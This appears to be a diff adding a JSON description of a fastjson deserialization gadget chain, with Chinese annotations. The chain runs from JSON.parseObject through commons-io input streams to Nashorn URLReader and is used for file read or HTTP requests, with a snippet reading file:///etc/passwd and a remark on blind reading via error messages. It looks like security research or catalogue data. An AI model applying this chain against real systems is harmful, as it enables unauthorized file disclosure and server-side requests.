@@ -1,0 +1,72 @@
+{
+  "entry": "JSON.parseObject",
+  "sink": "URLReader 读文件 / FileWriter 写文件",
+  "nodes": [
+    {
+      "id": "n1",
+      "layer": 0,
+      "type": "entry",
+      "title": "入口 parseObject",
+      "className": "com.alibaba.fastjson.JSON",
+      "method": "parseObject",
+      "desc": "可控 JSON 触发 commons-io 对象构造。",
+      "params": [],
+      "code": "JSON.parseObject(text);",
+      "next": [
+        "n2"
+      ]
+    },
+    {
+      "id": "n2",
+      "layer": 3,
+      "type": "gadget",
+      "title": "构造 BOMInputStream/ReaderInputStream",
+      "className": "org.apache.commons.io.input.BOMInputStream",
+      "method": "<init>",
+      "desc": "包装 URLReader，读取目标 URL/file。",
+      "params": [
+        {
+          "name": "delegate",
+          "value": "ReaderInputStream(URLReader)",
+          "desc": "读取源"
+        }
+      ],
+      "code": "URLReader r = new URLReader(new URL(\"file:///etc/passwd\"));\nBOMInputStream b = new BOMInputStream(new ReaderInputStream(r));",
+      "next": [
+        "n3"
+      ]
+    },
+    {
+      "id": "n3",
+      "layer": 4,
+      "type": "trigger",
+      "title": "读取/写出触发",
+      "className": "org.apache.commons.io.input.ReaderInputStream",
+      "method": "read",
+      "desc": "读取时触发 URLReader，错误信息可用于盲读。",
+      "params": [],
+      "code": "int c = readerInputStream.read();",
+      "next": [
+        "n4"
+      ]
+    },
+    {
+      "id": "n4",
+      "layer": 5,
+      "type": "sink",
+      "title": "URLReader 访问文件/HTTP",
+      "className": "jdk.nashorn.api.scripting.URLReader",
+      "method": "<init>",
+      "desc": "读取 file:/// 得到文件内容或发起 HTTP。",
+      "params": [
+        {
+          "name": "url",
+          "value": "file:///...",
+          "desc": "目标资源"
+        }
+      ],
+      "code": "public URLReader(URL url) { this.url = url; }",
+      "next": []
+    }
+  ]
+}
